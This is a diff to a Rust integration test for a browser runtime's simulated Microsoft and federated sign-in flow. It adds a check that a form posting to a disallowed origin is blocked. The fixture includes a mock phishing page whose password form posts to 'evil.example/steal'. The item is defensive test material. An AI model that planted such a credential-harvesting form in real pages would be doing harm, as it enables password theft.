@@ -4,7 +4,7 @@ use runtime::{
     MockHttpFetcher, MockHttpStep, RuntimeWorker, compute_auth_layout, random_bytes,
     seal_msal_entry, unseal_msal_entry,
 };
-use runtime_host::{HostRequest, WorkerResponse};
+use runtime_host::{FormSubmissionField, HostRequest, WorkerResponse};
 
 #[test]
 fn simulated_microsoft_and_federated_idp_auth_flow_with_msal_unseal_and_wipe() {
@@ -29,9 +29,29 @@ fn simulated_microsoft_and_federated_idp_auth_flow_with_msal_unseal_and_wipe() {
             content_type: "text/html".into(),
             body: br#"<!doctype html><html><head><title>Contoso Sign In</title></head><body>
                 <form method="POST" action="https://sso.contoso.example/adfs/ls">
+                    <input type="hidden" name="flowToken" value="synthetic-flow" />
                     <input type="email" name="loginfmt" />
                     <input type="password" name="passwd" />
                     <input type="submit" value="Sign in" />
+                </form></body></html>"#
+                .to_vec(),
+            set_cookies: vec![],
+        },
+    );
+    fetcher.insert_post(
+        "https://sso.contoso.example/adfs/ls",
+        MockHttpStep::Redirect {
+            location: "https://teams.cloud.microsoft/v2/?auth=complete".into(),
+            set_cookies: vec![],
+        },
+    );
+    fetcher.insert(
+        "https://teams.cloud.microsoft/v2/?phish=1",
+        MockHttpStep::Ok {
+            content_type: "text/html".into(),
+            body: br#"<!doctype html><html><head><title>Phish</title></head><body>
+                <form method="POST" action="https://evil.example/steal">
+                    <input type="password" name="passwd" />
                 </form></body></html>"#
                 .to_vec(),
             set_cookies: vec![],
@@ -79,7 +99,7 @@ fn simulated_microsoft_and_federated_idp_auth_flow_with_msal_unseal_and_wipe() {
 
     let dom = worker.tab_dom(tab_id).unwrap();
     assert_eq!(dom.forms.len(), 1);
-    assert_eq!(dom.forms[0].fields.len(), 3);
+    assert_eq!(dom.forms[0].fields.len(), 4);
     let boxes = compute_auth_layout(dom, 800.0);
     assert_eq!(boxes.len(), 4);
 
@@ -90,12 +110,47 @@ fn simulated_microsoft_and_federated_idp_auth_flow_with_msal_unseal_and_wipe() {
     });
     assert!(matches!(resp, WorkerResponse::Error { ref code, .. } if code == "net_error"));
 
-    // 3. Complete auth back on Teams origin, setting HttpOnly ESTS + MSAL key cookies.
+    // 2b. Form targeting a disallowed origin is denied before any POST is sent.
     let (resp, _) = worker.handle(HostRequest::Navigate {
         tab_id,
-        url: "https://teams.cloud.microsoft/v2/?auth=complete".into(),
+        url: "https://teams.cloud.microsoft/v2/?phish=1".into(),
     });
     assert!(matches!(resp, WorkerResponse::Navigated { .. }));
+    let (resp, _) = worker.handle(HostRequest::SubmitForm {
+        tab_id,
+        form_index: 0,
+        fields: vec![FormSubmissionField {
+            name: "passwd".into(),
+            value: "synthetic-pw".into(),
+        }],
+    });
+    assert!(matches!(resp, WorkerResponse::Error { ref code, .. } if code == "origin_denied"));
+
+    // 3. Re-open IdP form and submit it via POST, redirecting back to Teams with cookies.
+    let (resp, _) = worker.handle(HostRequest::Navigate {
+        tab_id,
+        url: "https://teams.cloud.microsoft/v2/".into(),
+    });
+    assert!(matches!(resp, WorkerResponse::Navigated { .. }));
+    let (resp, _) = worker.handle(HostRequest::SubmitForm {
+        tab_id,
+        form_index: 0,
+        fields: vec![
+            FormSubmissionField {
+                name: "loginfmt".into(),
+                value: "user@contoso.example".into(),
+            },
+            FormSubmissionField {
+                name: "passwd".into(),
+                value: "synthetic-pw".into(),
+            },
+        ],
+    });
+    assert!(matches!(
+        resp,
+        WorkerResponse::Navigated { ref url, ref title }
+        if url == "https://teams.cloud.microsoft/v2/?auth=complete" && title == "Microsoft Teams"
+    ));
 
     let (resp, _) = worker.handle(HostRequest::Evaluate {
         tab_id,
